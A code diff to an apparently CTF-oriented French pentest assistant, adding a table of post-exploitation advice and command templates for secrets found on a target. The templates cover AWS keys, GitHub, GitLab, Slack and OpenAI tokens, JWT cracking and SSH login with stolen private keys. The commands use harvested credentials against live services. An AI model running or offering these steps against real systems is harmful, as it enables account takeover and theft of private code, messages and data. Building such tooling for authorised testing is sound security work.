@@ -805,6 +805,97 @@ def _entry_quests(state: State, sig: dict) -> list[dict]:
     return out
 
 
+# Secrets reconnaissables à leur forme (postexploit._PATTERNS) : que faire d'un coup, une fois
+# trouvés. `findings_to_creds` range leur kind d'origine dans `source` ("post-exploit : <kind>"),
+# pas dans `kind` du Cred (réduit à "mot de passe" / "hash" / "autre") : on le relit depuis là.
+# (titre, pourquoi, modèle de commande, sévérité) — commande construite sans .format() : un secret
+# qui contient lui-même des accolades ({...}) ne doit pas casser le gabarit.
+_SECRET_ADVICE = {
+    "Clé AWS": (
+        "Utiliser la clé d'accès AWS trouvée",
+        "Une clé d'accès (AKIA/ASIA...) ne sert à rien seule : il lui faut sa clé secrète "
+        "(aws_secret_access_key), souvent juste à côté dans le même fichier ou les mêmes "
+        "variables d'environnement. Les deux en main, vérifie l'identité puis énumère les droits "
+        "(buckets S3 publics, rôles IAM assumables, instances EC2).",
+        lambda secret, user, target: f"export AWS_ACCESS_KEY_ID='{secret}' "
+                                      "AWS_SECRET_ACCESS_KEY='<CLE_SECRETE>' && aws sts get-caller-identity",
+        "high",
+    ),
+    "Jeton GitHub": (
+        "Utiliser le jeton GitHub trouvé",
+        "Vérifie ses droits puis liste les dépôts accessibles : un jeton CI (ghs_) ou un PAT "
+        "(ghp_) donne souvent accès à du code privé ou aux secrets Actions.",
+        lambda secret, user, target: f"curl -s -H 'Authorization: token {secret}' https://api.github.com/user "
+                                      f"&& echo && curl -s -H 'Authorization: token {secret}' "
+                                      "https://api.github.com/user/repos",
+        "high",
+    ),
+    "Jeton GitLab": (
+        "Utiliser le jeton GitLab trouvé",
+        "Vérifie ses droits puis les projets accessibles : les variables CI/CD d'un projet "
+        "GitLab cachent souvent d'autres secrets.",
+        lambda secret, user, target: f"curl -sk --header 'PRIVATE-TOKEN: {secret}' "
+                                      f"https://{target}/api/v4/user",
+        "high",
+    ),
+    "Jeton Slack": (
+        "Utiliser le jeton Slack trouvé",
+        "auth.test confirme le workspace et les droits du jeton (xoxb = bot, xoxp = "
+        "utilisateur) : liste ensuite les canaux et lis les messages, parfois avec d'autres "
+        "secrets dedans.",
+        lambda secret, user, target: f"curl -s -X POST https://slack.com/api/auth.test "
+                                      f"-H 'Authorization: Bearer {secret}'",
+        "medium",
+    ),
+    "Clé Google": (
+        "Utiliser la clé API Google trouvée",
+        "Une clé API Google (pas un jeton OAuth) ouvre les API activées sur son projet "
+        "(Maps, Firebase, YouTube...). Teste-la sur une API courante : une erreur de clé "
+        "invalide la distingue d'une simple erreur de quota ou de droits.",
+        lambda secret, user, target: "curl -s 'https://maps.googleapis.com/maps/api/geocode/json"
+                                      f"?address=test&key={secret}'",
+        "medium",
+    ),
+    "Jeton JWT": (
+        "Décoder et attaquer le jeton JWT trouvé",
+        "Décode d'abord les claims (algorithme, expiration, rôle) en base64. Si l'algorithme "
+        "est HS256, tente de casser le secret avec jwt_tool ou hashcat (mode 16500) ; sinon "
+        "regarde si « alg: none » est accepté.",
+        lambda secret, user, target: f"cut -d. -f2 <<< '{secret}' | base64 -d 2>/dev/null; echo; "
+                                      f"jwt_tool '{secret}' -C -d /usr/share/wordlists/rockyou.txt",
+        "medium",
+    ),
+    "Clé API OpenAI": (
+        "Utiliser la clé API OpenAI trouvée",
+        "Vérifie d'abord qu'elle fonctionne en listant les modèles disponibles, puis regarde ce que "
+        "le compte y stocke : fichiers uploadés (souvent des données de fine-tuning, parfois le "
+        "flag lui-même) et jobs de fine-tuning en cours. Une clé sk-proj-/sk-svcacct-/sk-admin- est "
+        "limitée à son projet ; une clé sk- historique peut couvrir tout le compte (facturation "
+        "incluse, donc un coût réel à l'abus).",
+        lambda secret, user, target: f"curl -s https://api.openai.com/v1/models -H 'Authorization: Bearer {secret}' "
+                                      "| head -c 300; echo; "
+                                      f"curl -s https://api.openai.com/v1/files -H 'Authorization: Bearer {secret}'; echo; "
+                                      f"curl -s https://api.openai.com/v1/fine_tuning/jobs -H 'Authorization: Bearer {secret}'",
+        "medium",
+    ),
+    "Clé privée": (
+        "Se connecter avec la clé privée trouvée",
+        "Colle-la dans un fichier, retire ses droits de groupe/autres (sinon SSH la refuse), "
+        "puis connecte-toi directement. Si elle est chiffrée, casse sa phrase de passe avec "
+        "ssh2john + hashcat/john avant.",
+        lambda secret, user, target: f"chmod 600 cle_trouvee && ssh -i cle_trouvee {user}@{target}",
+        "high",
+    ),
+    "URI avec identifiants": (
+        "Se connecter avec l'URI trouvée",
+        "L'URI porte déjà l'hôte, le port et les identifiants : connecte-toi avec le client du "
+        "bon protocole (mongosh, psql, redis-cli -u, mysql --user=... -p, selon son schéma).",
+        lambda secret, user, target: f"echo '{secret}'   # mongosh / psql / redis-cli -u / mysql --> adapte selon le schéma",
+        "high",
+    ),
+}
+
+
 def _side_quests(state: State) -> list[dict]:
     pv = state.privesc or {}
     is_win = str(pv.get("os", "linux")).startswith("win")
@@ -843,6 +934,20 @@ def _side_quests(state: State) -> list[dict]:
                     "why": "Les utilisateurs réutilisent leurs mots de passe : teste su et SSH sur chaque compte.",
                     "command": f"su {c.user or 'root'}   # ou: ssh {c.user or 'root'}@127.0.0.1", "ref": "",
                     "auto": False, "cred_id": c.id})
+    # Chaque clé API / jeton / clé privée trouvée (forme reconnue par postexploit._PATTERNS) :
+    # quoi en faire tout de suite, pas juste le regarder.
+    for c in state.creds:
+        secret = (c.secret or "").strip()
+        origin = c.source.removeprefix("post-exploit : ") if c.source.startswith("post-exploit : ") else ""
+        advice = _SECRET_ADVICE.get(origin)
+        if not secret or not advice or secret in seen:
+            continue
+        seen.add(secret)
+        title, why, build_cmd, severity = advice
+        out.append({"id": f"side:cred:{origin}:{hashlib.sha256(secret.encode()).hexdigest()[:10]}", "line": "side",
+                    "cat": "creds", "title": title, "status": "todo", "severity": severity, "why": why,
+                    "command": build_cmd(secret, c.user or "root", state.target), "ref": "",
+                    "local": True, "auto": False, "cred_id": c.id})
     return out
 
 
